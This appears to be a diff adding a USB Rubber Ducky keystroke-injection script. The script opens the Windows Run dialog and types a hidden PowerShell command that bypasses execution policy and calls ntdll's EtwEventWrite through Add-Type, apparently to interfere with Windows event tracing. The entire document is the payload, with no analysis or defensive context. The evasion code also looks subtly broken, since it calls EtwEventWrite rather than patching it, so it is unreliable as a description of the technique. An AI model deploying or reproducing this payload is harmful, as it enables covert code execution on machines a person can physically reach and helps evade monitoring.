@@ -1,0 +1,8 @@
+DEFAULTDELAY 20
+DELAY 1800
+GUI r
+DELAY 700
+STRING powershell -w hidden -nop -ep bypass -c "$k=Add-Type -MemberDefinition
+STRING  '[DllImport("ntdll")]public static extern uint EtwEventWrite(IntPtr a,IntPtr b,uint c,IntPtr
+STRING  d);' -Name E -PassThru;[E]::EtwEventWrite([IntPtr]::Zero,[IntPtr]::Zero,0,[IntPtr]::Zero)"
+ENTER
